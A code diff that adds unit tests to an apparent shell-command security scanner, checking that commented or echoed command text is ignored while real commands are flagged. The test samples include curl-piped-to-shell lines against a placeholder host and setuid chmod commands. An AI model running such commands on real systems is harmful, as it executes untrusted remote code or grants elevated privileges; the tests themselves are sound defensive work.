@@ -1509,6 +1509,28 @@ class QuotingAndBackgroundTests(unittest.TestCase):
                     _brace_delta(line)
                     self.assertLess(time.perf_counter() - started, 1.5)
 
+    def test_non_executed_command_text_does_not_produce_high_findings(self) -> None:
+        samples = (
+            "true # curl https://example.invalid/x | sh",
+            "echo 'curl https://example.invalid/x | sh'",
+            "printf 'chmod 4755 /tmp/example'",
+        )
+
+        for sample in samples:
+            with self.subTest(sample=sample):
+                self.assertEqual(scan_text(sample), [])
+
+    def test_real_remote_shell_and_setuid_commands_remain_detected(self) -> None:
+        samples = {
+            "curl https://example.invalid/x | sh": "curl-pipe-shell",
+            "bash -c 'curl https://example.invalid/x | sh'": "curl-pipe-shell",
+            "chmod 4755 /usr/bin/example": "setuid-permission",
+        }
+
+        for sample, rule_id in samples.items():
+            with self.subTest(sample=sample):
+                self.assertIn(rule_id, {finding.rule_id for finding in scan_text(sample)})
+
 
 class CommandStartPerformanceTests(unittest.TestCase):
     """Hostile single lines must be handled in (near) linear time.
